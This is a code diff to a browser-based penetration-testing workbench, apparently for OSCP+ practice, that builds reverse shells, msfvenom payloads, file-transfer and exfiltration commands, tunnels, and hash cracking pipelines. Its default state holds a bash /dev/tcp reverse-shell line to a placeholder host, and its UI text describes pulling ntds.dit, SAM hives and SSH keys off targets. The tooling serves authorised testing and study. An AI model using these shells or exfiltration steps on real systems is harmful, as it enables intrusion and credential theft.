@@ -94,18 +94,19 @@
     // File Transfer
     tfDir: 'linux-in',        // 'linux-in' | 'win-in' | 'exfil'
     tfFile: 'linpeas.sh',
-    tfPort: '8000',
+    tfPort: null,
+    tfServeDir: '~/.obol/arsenal/www',
     // Pivot & Tunnels
-    pivScenario: 'local-forward', // 'local-forward' | 'subnet-route' | 'reverse-relay'
-    pivTool: 'chisel',        // 'chisel' | 'ligolo' | 'ssh' | 'native'
+    pivScenario: 'local-forward', // 'local-forward' | 'subnet-route' | 'reverse-relay' | 'double-pivot'
+    pivTool: 'ligolo',        // 'ligolo' | 'chisel' | 'ssh' | 'native'
     pivValue: '8080',
-    pivChiselPort: '8000',
-    pivSocksPort: '1080',
+    pivChiselPort: null,
+    pivSocksPort: null,
     // Hash ID
     hashInput: '',
     showJohnExtractors: false,
     // Encode & Decode
-    codecInput: 'bash -i >& /dev/tcp/10.10.14.2/4444 0>&1',
+    codecInput: 'bash -i >& /dev/tcp/198.51.100.5/443 0>&1',
     codecMode: 'encode',      // 'decode' | 'encode' | 'scenarios'
     codecScenario: 'linux-rce',
     codecStack: [],           // [{ label, before, after }]
@@ -139,8 +140,11 @@
     sprayWindow: '30',
     sprayPasswords: '10',
     sprayMargin: '1',
-    sprayCandidate: 'Autumn2026!',
+    sprayCandidate: '',
     sprayUserFile: 'users.txt',
+    sprayUserEdited: false,
+    sprayPolicyKey: '',
+    lastCopiedCmd: ''
   };
 
   function resolveTabId(raw) {
@@ -157,21 +161,117 @@
     var eng = (OBOL.store && OBOL.store.active) ? OBOL.store.active() : null;
     var p = (eng && eng.params) || {};
     var facts = (OBOL.store && OBOL.store.factSet) ? OBOL.store.factSet() : null;
-    var dom = state.domain != null ? state.domain : (p.domain || '');
+    var pe = (OBOL.command && OBOL.command.PREVIEW_EXAMPLES) || {};
+    var bctx = (OBOL.bind && OBOL.bind.context) ? OBOL.bind.context() : null;
+    var bc = (bctx && bctx.context) || {};
+    var bt = (bctx && bctx.target) || {};
+
+    var targetIp = (state.target != null && state.target !== '')
+      ? state.target
+      : (bt.ip || bt.value || p.target || pe.target || '192.0.2.10');
+    var targetVal = (state.target != null && state.target !== '')
+      ? state.target
+      : (bt.value || bt.ip || p.target || pe.target || '192.0.2.10');
+
+    var lportDefault = bc.lport || (OBOL.ports && OBOL.ports.resolveLport ? OBOL.ports.resolveLport(eng, facts, { target: targetIp }).port : '443');
+    var httpDefault = bc.httpPort || (OBOL.ports && OBOL.ports.resolveStagingPort ? OBOL.ports.resolveStagingPort(eng, facts, { target: targetIp, servesArsenal: true }).port : '80');
+    var socksDefault = bc.socksPort || (OBOL.ports && OBOL.ports.resolveTunnelPort ? OBOL.ports.resolveTunnelPort(eng, 'socks', facts, targetIp) : '1080');
+    var ligoloDefault = bc.ligoloPort || (OBOL.ports && OBOL.ports.resolveTunnelPort ? OBOL.ports.resolveTunnelPort(eng, 'ligolo', facts, targetIp) : '11601');
+    var chiselDefault = bc.chiselPort || (OBOL.ports && OBOL.ports.resolveTunnelPort ? OBOL.ports.resolveTunnelPort(eng, 'chisel', facts, targetIp) : '8080');
+
+    var lhost = (state.lhost != null && state.lhost !== '') ? state.lhost : (bc.lhost || p.lhost || pe.lhost || '198.51.100.5');
+    var lport = (state.lport != null && state.lport !== '') ? state.lport : String(lportDefault);
+    var httpPort = (state.tfPort != null && state.tfPort !== '') ? state.tfPort : String(httpDefault);
+    var socksPort = (state.pivSocksPort != null && state.pivSocksPort !== '') ? state.pivSocksPort : String(socksDefault);
+    var chiselPort = (state.pivChiselPort != null && state.pivChiselPort !== '') ? state.pivChiselPort : String(chiselDefault);
+
+    var dom = (state.domain != null && state.domain !== '') ? state.domain : (bc.domain || bc.adDomain || p.domain || '');
     if (!dom && facts && facts.values) {
       var dv = facts.values('ad.domain_known')[0] || facts.values('host.domain')[0];
       if (dv) dom = dv.name || dv.domain || '';
     }
+    var adDomain = bc.adDomain || dom || pe.domain || 'example.internal';
+    var user = (state.user != null && state.user !== '') ? state.user : (bc.username || p.username || p.user || pe.user || 'svc_sql');
+    var password = bc.secret || p.password || pe.password || '<password>';
+    var nthash = bc.nthash || p.nt_hash || p.nthash || '';
+    var authType = bc.authType || (nthash && !bc.secret && !p.password ? 'ntlm' : 'password');
+    var realm = bc.realm || 'domain';
+    var dcIp = bc.dcIp || p.dc_ip || targetIp;
+    var url = (state.target != null && state.target !== '') ? ('http://' + state.target) : (bt.url || ('http://' + targetVal));
+    var preferInBand = Boolean(bc.preferInBand || (OBOL.ports && OBOL.ports.shouldPreferInBand && OBOL.ports.shouldPreferInBand(eng, facts, targetIp)));
+    var unbound = bctx ? Boolean(bctx.unbound) : Boolean(!eng || (!p.target && !p.lhost));
+    var examMode = Boolean(bc.examMode || (OBOL.profile && eng && eng.profile && OBOL.profile.isExamPlatform && OBOL.profile.isExamPlatform(eng.profile.platform)));
+
     return {
       engName: (eng && eng.name) || '',
-      lhost: state.lhost != null ? state.lhost : (p.lhost || '10.10.14.2'),
-      lport: state.lport != null ? state.lport : (p.lport || '4444'),
-      target: state.target != null ? state.target : (p.target || '10.10.10.10'),
-      domain: dom || 'acme.internal',
-      user: state.user != null ? state.user : (p.username || p.user || 'bob'),
-      password: p.password || 'Autumn2026!',
-      facts: facts
+      engagement: eng,
+      facts: facts,
+      unbound: unbound,
+      examMode: examMode,
+      preferInBand: preferInBand,
+      lhost: lhost,
+      lport: lport,
+      lportProtected: Boolean(OBOL.ports && OBOL.ports.isProtected && OBOL.ports.isProtected(eng, lport)),
+      httpPort: httpPort,
+      httpPortProtected: Boolean(OBOL.ports && OBOL.ports.isProtected && OBOL.ports.isProtected(eng, httpPort)),
+      socksPort: socksPort,
+      ligoloPort: String(ligoloDefault),
+      chiselPort: chiselPort,
+      target: targetVal,
+      targetIp: targetIp,
+      url: url,
+      subnet: bt.subnet || '172.16.5.0/24',
+      domain: dom || adDomain,
+      adDomain: adDomain,
+      dcIp: dcIp,
+      user: user,
+      password: password,
+      nthash: nthash,
+      authType: authType,
+      realm: realm
     };
+  }
+
+  function wbStatusBanners(p, opts) {
+    opts = opts || {};
+    var html = '';
+    if (p.unbound) {
+      html += '<div class="tb-info wb-status-banner"><span class="tb-badge tb-badge-unbound">Unbound Example Preview</span>'
+        + '<span>Showing RFC 5737 preview placeholders (<code>' + esc(p.lhost) + '</code> / <code>' + esc(p.target) + '</code>). Bind an active target or LHOST above before running.</span></div>';
+    }
+    if (p.preferInBand && opts.showInBand !== false) {
+      html += '<div class="tb-warn wb-status-banner"><strong>In-Band (Zero Outbound) Active:</strong> Outbound TCP egress from <code>' + esc(p.targetIp) + '</code> is blocked or restricted. Prefer in-band Base64/session transfers and existing shells over reverse callbacks.</div>';
+    }
+    if (opts.portProtected && opts.portValue) {
+      html += '<div class="tb-warn wb-status-banner"><strong>Protected Port Conflict:</strong> Port <code>:' + esc(opts.portValue) + '</code> is locked as <code>Protected</code> in Port Drawer. '
+        + '<button type="button" class="btn-ghost wb-chain-btn" data-wb-rotate-port="' + esc(opts.portKind || 'lport') + '">Rotate to Safe Port</button></div>';
+    }
+    if (opts.examRestricted) {
+      html += '<div class="tb-warn wb-status-banner"><span class="tb-badge tb-badge-warn">OSCP+ 1-Target Metasploit Restriction</span>'
+        + '<span>' + esc(opts.examWarning || 'Meterpreter and multi/handler consume your 1-target Metasploit exam allowance on OSCP+. Prefer stageless shell_reverse_tcp payloads caught with nc.') + '</span></div>';
+    }
+    return html;
+  }
+
+  function wbCrossLinkBar(links) {
+    if (!links || !links.length) return '';
+    return '<div class="tb-cross-bar wb-cross-bar"><span class="wb-refs-l">Paired CLI Builders in Tools:</span>'
+      + links.map(function (l) {
+          return '<a class="wb-fill-chip" href="' + esc(l.href) + '">' + esc(l.label) + ' &rarr;</a>';
+        }).join('')
+      + '</div>';
+  }
+
+  function wbIngestDrawer(studioId, p) {
+    var tgt = p.targetIp || p.target || 'target';
+    return '<details class="tb-ingest-drawer wb-ingest-drawer" data-wb-ingest-studio="' + esc(studioId) + '">'
+      + '<summary class="tb-ingest-sum">Paste Output -&gt; Ingest to Target (<code>' + esc(tgt) + '</code>)</summary>'
+      + '<div class="tb-ingest-body">'
+      + '<textarea class="wb-textarea wb-ingest-ta" rows="4" placeholder="Paste terminal output from the command above to mint engagement facts directly onto ' + esc(tgt) + ' without leaving Workbench..." spellcheck="false"></textarea>'
+      + '<div class="tb-ingest-actions">'
+      + '<button type="button" class="wb-go wb-ingest-btn" data-wb-ingest-go="' + esc(studioId) + '" style="margin-top:0">Ingest to Target (' + esc(tgt) + ')</button>'
+      + '<span class="wb-hint wb-ingest-msg"></span>'
+      + '</div></div></details>';
   }
 
   function sanitizeWbParam(key, raw) {
@@ -197,6 +297,7 @@
   function locusClass(locus) {
     var l = String(locus || '').toLowerCase();
     if (l.indexOf('kali') === 0) return 'wb-loc-kali';
+    if (l.indexOf('ligolo') === 0) return 'wb-loc-ligolo';
     if (l.indexOf('ps') === 0 || l.indexOf('c:') === 0) return 'wb-loc-win';
     if (l.indexOf('target') === 0) return 'wb-loc-target';
     return 'wb-loc-payload';
@@ -259,8 +360,10 @@
 
   function revshellSubContent(p) {
     var sub = state.rsSubmode || 'oneliners';
-    if (sub === 'tty') {
-      return '<div class="wb-tty-grid">'
+      if (sub === 'tty') {
+      var needSudo = parseInt(p.lport, 10) > 0 && parseInt(p.lport, 10) < 1024;
+      return wbStatusBanners(p, { portProtected: p.lportProtected, portValue: p.lport, portKind: 'lport' })
+        + '<div class="wb-tty-grid">'
         + (W.TTY_RECIPES || []).map(function (r) {
             return '<div class="wb-step-card wb-card-cyan">'
               + '<div class="wb-step-card-h"><span class="wb-badge wb-badge-cyan">' + esc(r.os.toUpperCase()) + '</span><strong>' + esc(r.title) + '</strong></div>'
@@ -268,23 +371,34 @@
               + '<div class="wb-step-list">'
               + r.steps.map(function (st) {
                   var c = W.fill(st.cmd, p);
+                  if (needSudo && st.locus === 'kali$' && /\bnc\s+-lvnp\b/.test(c) && !/\bsudo\b/.test(c)) {
+                    c = c.replace(/\bnc\s+-lvnp\b/, 'sudo nc -lvnp');
+                  }
                   return '<div class="wb-step-item"><div class="wb-xform-l">' + esc(st.label) + '</div>' + cmdRow(c, '', '', { locus: st.locus }) + '</div>';
                 }).join('')
               + '</div></div>';
           }).join('')
-        + '</div>';
+        + '</div>'
+        + wbIngestDrawer('revshell', p);
     }
     if (sub === 'msfvenom') {
       var msf = W.buildMsfvenom(state.msfId, p);
-      return '<div class="wb-sub-section">'
-        + '<div class="wb-rs-group-h">Select Stager / Binary Format</div>'
+      return wbStatusBanners(p, {
+          portProtected: p.lportProtected,
+          portValue: p.lport,
+          portKind: 'lport',
+          examRestricted: msf.examRestricted,
+          examWarning: msf.examWarning
+        })
+        + '<div class="wb-sub-section">'
+        + '<div class="wb-rs-group-h">Select Stager / Binary Format (Stageless OSCP+ Safe Defaults)</div>'
         + '<div class="wb-rs-opts">'
         + (W.MSFVENOM_RECIPES || []).map(function (r) {
             var on = r.id === msf.recipe.id;
             return '<button type="button" class="wb-rs-opt' + (on ? ' on' : '') + '" data-wb-msf="' + esc(r.id) + '">' + esc(r.label) + '</button>';
           }).join('')
         + '</div>'
-        + '<p class="wb-note" id="wb-msf-note">' + esc(msf.recipe.note) + '</p>'
+        + '<p class="wb-note" id="wb-msf-note">' + esc(msf.note) + '</p>'
         + '<div class="wb-paired-grid">'
         + '<div class="wb-step-card wb-card-cyan">'
         + '<div class="wb-field-l">Step 1 · Generate Payload on Kali</div>'
@@ -296,7 +410,8 @@
         + '<div class="wb-field-l">Step 3 · Trigger on Target (' + esc(msf.recipe.ext) + ')</div>'
         + cmdRow(msf.runCmd, 'wb-msf-run', '', { locus: msf.recipe.os === 'windows' ? 'C:\\>' : 'target$' })
         + '<p class="wb-hash-note" style="margin-top:10px">Need to move <code>' + esc(msf.recipe.ext) + '</code> onto the box? <a href="#/workbench/transfer">Open File Transfer Builder &rarr;</a></p>'
-        + '</div></div></div>';
+        + '</div></div></div>'
+        + wbIngestDrawer('revshell', p);
     }
     if (sub === 'webshells') {
       var ws = (W.WEBSHELLS || []).filter(function (x) { return x.id === state.wsId; })[0] || W.WEBSHELLS[0];
@@ -338,7 +453,8 @@
       { id: 'urlall', label: 'Full Hex URL (%XX)' },
     ].filter(Boolean);
 
-    return '<div class="wb-rs-pick">'
+    return wbStatusBanners(p, { portProtected: p.lportProtected, portValue: p.lport, portKind: 'lport' })
+      + '<div class="wb-rs-pick">'
       + '<div class="wb-rs-group"><div class="wb-rs-group-h">Linux / Unix Shells</div><div class="wb-rs-opts">' + linux.map(pill).join('') + '</div></div>'
       + '<div class="wb-rs-group"><div class="wb-rs-group-h">Windows Shells</div><div class="wb-rs-opts">' + win.map(pill).join('') + '</div></div>'
       + '</div>'
@@ -359,7 +475,8 @@
       + cmdRow(c.payload, 'wb-rs-payload', '', { locus: c.entry.os === 'windows' ? 'PS C:\\>' : 'target$', chainable: true })
       + '</div></div>'
       + '<p class="wb-enc-note" id="wb-rs-encnote"' + (c.encNote ? '' : ' hidden') + '>' + esc(c.encNote) + '</p>'
-      + '<p class="wb-note" id="wb-rs-note">' + esc(c.entry.note) + '</p>';
+      + '<p class="wb-note" id="wb-rs-note">' + esc(W.fill(c.entry.note, p)) + '</p>'
+      + wbIngestDrawer('revshell', p);
   }
 
   function revshellPanel() {
@@ -374,13 +491,19 @@
     return '<div class="wb-panel wb-panel-cyan">'
       + '<div class="wb-panel-head">'
       + '<div><h2 class="wb-panel-title">' + (OBOL.ic ? OBOL.ic('terminal') : '') + 'Reverse Shells, Msfvenom, Webshells &amp; TTY Upgrade</h2>'
-      + '<p class="wb-panel-sub">Pre-filled with your active engagement LHOST (<code>' + esc(p.lhost) + '</code>) and LPORT (<code>' + esc(p.lport) + '</code>). Switch sub-tools below to stabilize a dumb shell or generate binaries.</p></div>'
+      + '<p class="wb-panel-sub">Pre-filled with your active engagement LHOST (<code>' + esc(p.lhost) + '</code>) and Port-Drawer LPORT (<code>' + esc(p.lport) + '</code>). Switch sub-tools below to stabilize a dumb shell or generate binaries.</p>'
+      + wbCrossLinkBar([
+          { label: 'Shell Station (#/tools/shell)', href: '#/tools/shell' },
+          { label: 'msfvenom Builder (#/tools/tb-msfvenom)', href: '#/tools/tb-msfvenom' },
+          { label: 'Listener Builder (#/tools/tb-nc-penelope)', href: '#/tools/tb-nc-penelope' }
+        ])
+      + '</div>'
       + '</div>'
       + '<div class="wb-params">'
       + '<label class="wb-param"><span>LHOST (Kali VPN IP)</span>'
-      + '<input id="wb-lhost" type="text" value="' + esc(p.lhost) + '" placeholder="10.10.14.2" autocomplete="off" spellcheck="false"></label>'
+      + '<input id="wb-lhost" type="text" value="' + esc(p.lhost) + '" placeholder="198.51.100.5" autocomplete="off" spellcheck="false"></label>'
       + '<label class="wb-param"><span>LPORT (Listener Port)</span>'
-      + '<input id="wb-lport" type="text" value="' + esc(p.lport) + '" placeholder="4444" autocomplete="off" spellcheck="false"></label>'
+      + '<input id="wb-lport" type="text" value="' + esc(p.lport) + '" placeholder="443" autocomplete="off" spellcheck="false"></label>'
       + '<span class="wb-hint">Find your VPN IP on Kali with <code>ip -br a show tun0</code></span>'
       + '</div>'
       + '<div class="wb-subtabs" role="tablist">'
@@ -409,13 +532,19 @@
     var plan = W.buildFileTransfer({
       direction: state.tfDir,
       file: state.tfFile,
-      port: state.tfPort,
+      httpPort: p.httpPort,
+      serveDir: state.tfServeDir || '~/.obol/arsenal/www',
       lhost: p.lhost,
-      target: p.target,
-      user: p.user
+      target: p.targetIp,
+      user: p.user,
+      password: p.password,
+      engagement: p.engagement,
+      facts: p.facts,
+      preferInBand: p.preferInBand
     });
-    return '<div class="wb-tf-dest-bar">'
-      + '<span class="wb-badge wb-badge-cyan">Source: ' + esc(plan.file) + '</span>'
+    return wbStatusBanners(p, { portProtected: p.httpPortProtected, portValue: p.httpPort, portKind: 'http' })
+      + '<div class="wb-tf-dest-bar">'
+      + '<span class="wb-badge wb-badge-cyan">Source: ' + esc(plan.serveDir + '/' + plan.baseName) + '</span>'
       + '<span class="wb-tf-arrow">&rarr;</span>'
       + '<span class="wb-badge wb-badge-emerald">Target Path: ' + esc(plan.dest) + '</span>'
       + '</div>'
@@ -442,21 +571,56 @@
                 : '')
             + '</div>';
         }).join('')
-      + '</div>';
+      + '</div>'
+      + wbIngestDrawer('transfer', p);
+  }
+
+  function wbStagingEntries() {
+    var raw = OBOL.TOOL_STAGING;
+    if (!raw) return [];
+    if (Array.isArray(raw)) {
+      return raw.map(function (it) {
+        return { id: it.id || '', file: it.file || it.filename || it.name || '', os: it.os || '', name: it.name || '' };
+      }).filter(function (x) { return Boolean(x.file); });
+    }
+    if (typeof raw === 'object') {
+      return Object.keys(raw).map(function (k) {
+        var it = raw[k] || {};
+        return { id: k, file: it.file || it.filename || k, os: it.os || '', name: it.name || k };
+      }).filter(function (x) { return Boolean(x.file); });
+    }
+    return [];
   }
 
   function transferPanel() {
+    var p = engParams();
     var dir = state.tfDir || 'linux-in';
     var presets = (W.FILE_TRANSFER_PRESETS && W.FILE_TRANSFER_PRESETS[dir]) || [];
+    var stagingItems = wbStagingEntries();
     var dirs = [
       { id: 'linux-in', title: 'Kali -> Linux Target', sub: 'Stage linpeas, pspy64, chisel, or exploits into /dev/shm', color: 'cyan' },
       { id: 'win-in',   title: 'Kali -> Windows Target', sub: 'Stage winPEAS, nc64, Potato, or SharpHound into C:\\Windows\\Temp', color: 'blue' },
       { id: 'exfil',    title: 'Target -> Kali (Exfil Loot)', sub: 'Pull BloodHound zips, SAM/SYSTEM hives, ntds.dit, or SSH keys back to Kali', color: 'amber' },
     ];
+    var arsenalSelect = stagingItems.length
+      ? '<label class="wb-param" style="flex:2 1 260px"><span>Arsenal Staged Payload (' + stagingItems.length + ' in ~/.obol/arsenal/www)</span>'
+        + '<select id="wb-tf-arsenal" class="wb-input"><option value="">-- Pick staged binary (' + stagingItems.length + ' available) --</option>'
+        + stagingItems.map(function (it) {
+            var fn = it.file;
+            var sel = state.tfFile === fn ? ' selected' : '';
+            return '<option value="' + esc(fn) + '"' + sel + '>' + esc(fn + (it.os ? ' (' + it.os + (it.name ? ' - ' + it.name : '') + ')' : '')) + '</option>';
+          }).join('')
+        + '</select></label>'
+      : '';
     return '<div class="wb-panel wb-panel-cyan">'
       + '<div class="wb-panel-head"><div>'
       + '<h2 class="wb-panel-title">' + (OBOL.ic ? OBOL.ic('layers') : '') + 'File Transfer &amp; Exfiltration Builder</h2>'
-      + '<p class="wb-panel-sub">Pick your transfer direction and click a common tool preset (or type your own filename). OBOL pairs the exact <strong>Step 1 (On Kali)</strong> and <strong>Step 2 (On Target)</strong> commands with safe writable paths.</p>'
+      + '<p class="wb-panel-sub">Serves <code>~/.obol/arsenal/www</code> on Port-Drawer HTTP port <code>' + esc(p.httpPort) + '</code> by default (auto-promoting Zero-Outbound Base64 when target egress is blocked).</p>'
+      + wbCrossLinkBar([
+          { label: 'File Transfer CLI Builder (#/tools/tb-file-transfer-helper)', href: '#/tools/tb-file-transfer-helper' },
+          { label: 'LinPEAS (#/tools/tb-linpeas)', href: '#/tools/tb-linpeas' },
+          { label: 'WinPEAS (#/tools/tb-winpeas)', href: '#/tools/tb-winpeas' }
+        ])
       + '</div></div>'
       + '<div class="wb-field-l" style="margin-top:0">1. Choose Direction</div>'
       + '<div class="wb-scenario-grid">'
@@ -468,7 +632,7 @@
             + '</button>';
         }).join('')
       + '</div>'
-      + '<div class="wb-field-l">2. Click a Payload Preset (or Enter Any Filename)</div>'
+      + '<div class="wb-field-l">2. Click a Payload Preset or Pick From Arsenal Staging</div>'
       + '<div class="wb-fill-chips" id="wb-tf-presets">'
       + presets.map(function (pr) {
           var on = state.tfFile === pr.file;
@@ -476,10 +640,13 @@
         }).join('')
       + '</div>'
       + '<div class="wb-params">'
-      + '<label class="wb-param" style="flex:2 1 260px"><span>Filename to Transfer</span>'
+      + arsenalSelect
+      + '<label class="wb-param" style="flex:1 1 200px"><span>Filename to Transfer</span>'
       + '<input id="wb-tf-input" type="text" value="' + esc(state.tfFile) + '" placeholder="linpeas.sh" autocomplete="off" spellcheck="false"></label>'
-      + '<label class="wb-param" style="flex:0 1 140px"><span>HTTP / Transfer Port</span>'
-      + '<input id="wb-tf-port" type="text" value="' + esc(state.tfPort) + '" placeholder="8000" autocomplete="off" spellcheck="false"></label>'
+      + '<label class="wb-param" style="flex:1 1 200px"><span>Staging Directory on Kali</span>'
+      + '<input id="wb-tf-dir" type="text" value="' + esc(state.tfServeDir || '~/.obol/arsenal/www') + '" placeholder="~/.obol/arsenal/www" autocomplete="off" spellcheck="false"></label>'
+      + '<label class="wb-param" style="flex:0 1 130px"><span>HTTP / Transfer Port</span>'
+      + '<input id="wb-tf-port" type="text" value="' + esc(p.httpPort) + '" placeholder="80" autocomplete="off" spellcheck="false"></label>'
       + '</div>'
       + '<div id="wb-tf-out">' + renderTransferOut() + '</div>'
       + '</div>';
@@ -487,13 +654,14 @@
 
   // ── 3. Scenario-First Pivoting, Port-Forward & Tunnel Builder ───────────────────────────────
   function renderPivotSvg(scenId) {
+    var lp = esc(engParams().lport || '443');
     if (scenId === 'local-forward' || scenId === 'local-port') {
       return '<svg class="wb-piv-svg" viewBox="0 0 280 44" aria-hidden="true"><rect x="4" y="8" width="64" height="28" rx="6" fill="#0c192c" stroke="#22d3ee" stroke-width="1.5"/><text x="36" y="26" fill="#22d3ee" font-size="10" font-family="monospace" text-anchor="middle">Kali</text><path d="M72 22 H122" stroke="#22d3ee" stroke-width="1.8" stroke-dasharray="4 2"/><rect x="124" y="8" width="70" height="28" rx="6" fill="#0f172a" stroke="#f59e0b" stroke-width="1.5"/><text x="159" y="26" fill="#fbbf24" font-size="10" font-family="monospace" text-anchor="middle">Pivot Box</text><path d="M196 22 H214" stroke="#34d399" stroke-width="1.8"/><rect x="216" y="8" width="60" height="28" rx="6" fill="#06281e" stroke="#10b981" stroke-width="1.5"/><text x="246" y="26" fill="#34d399" font-size="9.5" font-family="monospace" text-anchor="middle">127.0.0.1</text></svg>';
     }
     if (scenId === 'subnet-route' || scenId === 'subnet') {
       return '<svg class="wb-piv-svg" viewBox="0 0 280 44" aria-hidden="true"><rect x="4" y="8" width="64" height="28" rx="6" fill="#0c192c" stroke="#22d3ee" stroke-width="1.5"/><text x="36" y="26" fill="#22d3ee" font-size="10" font-family="monospace" text-anchor="middle">Kali</text><path d="M72 22 H118" stroke="#a855f7" stroke-width="2"/><rect x="120" y="8" width="68" height="28" rx="6" fill="#0f172a" stroke="#a855f7" stroke-width="1.5"/><text x="154" y="26" fill="#c084fc" font-size="10" font-family="monospace" text-anchor="middle">Dual-NIC</text><path d="M190 22 H210" stroke="#34d399" stroke-width="1.8"/><rect x="212" y="8" width="64" height="28" rx="6" fill="#06281e" stroke="#10b981" stroke-width="1.5"/><text x="244" y="26" fill="#34d399" font-size="9.5" font-family="monospace" text-anchor="middle">172.16.x/24</text></svg>';
     }
-    return '<svg class="wb-piv-svg" viewBox="0 0 280 44" aria-hidden="true"><rect x="4" y="8" width="68" height="28" rx="6" fill="#06281e" stroke="#10b981" stroke-width="1.5"/><text x="38" y="26" fill="#34d399" font-size="9.5" font-family="monospace" text-anchor="middle">Internal</text><path d="M74 22 H116" stroke="#f43f5e" stroke-width="1.8"/><rect x="118" y="8" width="70" height="28" rx="6" fill="#0f172a" stroke="#f59e0b" stroke-width="1.5"/><text x="153" y="26" fill="#fbbf24" font-size="10" font-family="monospace" text-anchor="middle">Pivot:4444</text><path d="M190 22 H214" stroke="#22d3ee" stroke-width="1.8"/><rect x="216" y="8" width="60" height="28" rx="6" fill="#0c192c" stroke="#22d3ee" stroke-width="1.5"/><text x="246" y="26" fill="#22d3ee" font-size="10" font-family="monospace" text-anchor="middle">Kali:4444</text></svg>';
+    return '<svg class="wb-piv-svg" viewBox="0 0 280 44" aria-hidden="true"><rect x="4" y="8" width="68" height="28" rx="6" fill="#06281e" stroke="#10b981" stroke-width="1.5"/><text x="38" y="26" fill="#34d399" font-size="9.5" font-family="monospace" text-anchor="middle">Internal</text><path d="M74 22 H116" stroke="#f43f5e" stroke-width="1.8"/><rect x="118" y="8" width="70" height="28" rx="6" fill="#0f172a" stroke="#f59e0b" stroke-width="1.5"/><text x="153" y="26" fill="#fbbf24" font-size="10" font-family="monospace" text-anchor="middle">Pivot:' + lp + '</text><path d="M190 22 H214" stroke="#22d3ee" stroke-width="1.8"/><rect x="216" y="8" width="60" height="28" rx="6" fill="#0c192c" stroke="#22d3ee" stroke-width="1.5"/><text x="246" y="26" fill="#22d3ee" font-size="10" font-family="monospace" text-anchor="middle">Kali:' + lp + '</text></svg>';
   }
 
   function renderPivotOut() {
@@ -504,22 +672,28 @@
       value: state.pivValue,
       lhost: p.lhost,
       lport: p.lport,
-      target: p.target,
+      target: p.targetIp,
       user: p.user,
-      chiselPort: state.pivChiselPort,
-      socksPort: state.pivSocksPort
+      chiselPort: p.chiselPort,
+      socksPort: p.socksPort,
+      ligoloPort: p.ligoloPort,
+      engagement: p.engagement,
+      facts: p.facts
     });
-    return '<div class="wb-step-card wb-card-cyan">'
+    return wbStatusBanners(p, { showInBand: false })
+      + '<div class="wb-step-card wb-card-cyan">'
       + '<div class="wb-step-card-h"><span class="wb-badge wb-badge-cyan">' + esc(plan.tool.toUpperCase()) + '</span><strong>Step-by-Step Tunnel Sequence</strong></div>'
       + '<p class="wb-hash-note">' + esc(plan.note) + '</p>'
       + '<div class="wb-step-list">'
       + plan.steps.map(function (st) {
           return '<div class="wb-step-item"><div class="wb-xform-l">' + esc(st.label) + '</div>' + cmdRow(st.cmd, '', '', { locus: st.locus }) + '</div>';
         }).join('')
-      + '</div></div>';
+      + '</div></div>'
+      + wbIngestDrawer('pivot', p);
   }
 
   function pivotPanel() {
+    var p = engParams();
     var scen = (W.PIVOT_SCENARIOS || []).filter(function (s) { return s.id === state.pivScenario; })[0] || W.PIVOT_SCENARIOS[0];
     var tools = state.pivScenario === 'reverse-relay'
       ? [
@@ -535,7 +709,13 @@
     return '<div class="wb-panel wb-panel-cyan">'
       + '<div class="wb-panel-head"><div>'
       + '<h2 class="wb-panel-title">' + (OBOL.ic ? OBOL.ic('git-branch') : '') + 'Scenario-First Pivot, Port-Forward &amp; Tunnel Builder</h2>'
-      + '<p class="wb-panel-sub">Pick the picture that matches your situation and fill in the <strong>single target value</strong>. Everything else is auto-filled from your engagement.</p>'
+      + '<p class="wb-panel-sub">Port-Drawer resolved tunnel ports: Ligolo <code>' + esc(p.ligoloPort) + '</code>, SOCKS <code>' + esc(p.socksPort) + '</code> (<code>~/.obol/proxychains.conf</code>), Chisel <code>' + esc(p.chiselPort) + '</code>.</p>'
+      + wbCrossLinkBar([
+          { label: 'Pivot Station (#/tools/pivot)', href: '#/tools/pivot' },
+          { label: 'Ligolo-ng Builder (#/tools/tb-ligolo-ng)', href: '#/tools/tb-ligolo-ng' },
+          { label: 'Chisel Builder (#/tools/tb-chisel)', href: '#/tools/tb-chisel' },
+          { label: 'Proxychains Builder (#/tools/tb-proxychains)', href: '#/tools/tb-proxychains' }
+        ])
       + '</div></div>'
       + '<div class="wb-field-l" style="margin-top:0">1. What Are You Trying To Reach?</div>'
       + '<div class="wb-scenario-grid">'
@@ -579,8 +759,23 @@
     { label: 'AS-REP ($krb5asrep$)',    val: '$krb5asrep$23$bob@ACME.INTERNAL:a1b2c3d4e5f60718293a4b5c6d7e8f90$0102030405060708090a0b0c0d0e0f10' },
     { label: 'NetNTLMv2 (Responder)',   val: 'bob::ACME:1122334455667788:a1b2c3d4e5f60718293a4b5c6d7e8f90:010100000000000000112233445566778899aabbccddeeff' },
     { label: 'Linux /etc/shadow ($6$)', val: 'bob:$6$rounds=5000$saltsalt$abcDEF0123456789./abcDEF0123456789./abcDEF0123456789.:19400:0:99999:7:::' },
+    { label: 'Timeroast ($sntp-ms$)',   val: '1004:$sntp-ms$a1b2c3d4e5f60718293a4b5c6d7e8f90$0102030405060708090a0b0c0d0e0f101112131415161718191a1b1c1d1e1f202122232425262728292a2b2c2d2e2f30' },
     { label: 'bcrypt ($2b$)',           val: '$2b$12$abcdefghijklmnopqrstuuABCDEFGHIJKLMNOPQRSTUVWXYZ01234' },
   ];
+
+  function workspaceCapturedHashes() {
+    try {
+      var fs = OBOL.store && OBOL.store.factSet ? OBOL.store.factSet() : null;
+      var out = [];
+      ((fs && fs.facts) || []).forEach(function (f) {
+        if (/^hash\./.test(f.kind) && f.value) {
+          var hv = typeof f.value === 'string' ? f.value : (f.value.hash || f.value.raw || '');
+          if (hv && out.length < 4) out.push({ kind: f.kind, val: String(hv) });
+        }
+      });
+      return out;
+    } catch (e) { return []; }
+  }
 
   function renderHashResults(raw) {
     var nz = W.normalizeHash(raw);
@@ -605,6 +800,10 @@
           var mode = c.mode != null ? '<span class="wb-mode">hashcat -m ' + c.mode + '</span>' : '<span class="wb-mode wb-mode-none">no hashcat mode</span>';
           var john = c.john ? '<span class="wb-john">john --format=' + esc(c.john) + '</span>' : '';
           var pipe = W.crackPipelineCmds ? W.crackPipelineCmds(c, nz.cleaned, { username: nz.username }) : [];
+          var kpExtra = (c.mode === 13400 && W.keepassInspectCmds)
+            ? ('<div class="wb-xform-note" style="margin-top:8px">Post-Crack Vault Inspection (<a href="#/tools/tb-keepassxc-cli">tb-keepassxc-cli</a>):</div>'
+              + W.keepassInspectCmds('Database.kdbx').map(function (st) { return cmdRow(st.cmd, '', '', { locus: st.locus }); }).join(''))
+            : '';
           return '<div class="wb-hash-card' + (i === 0 ? ' top' : '') + '">'
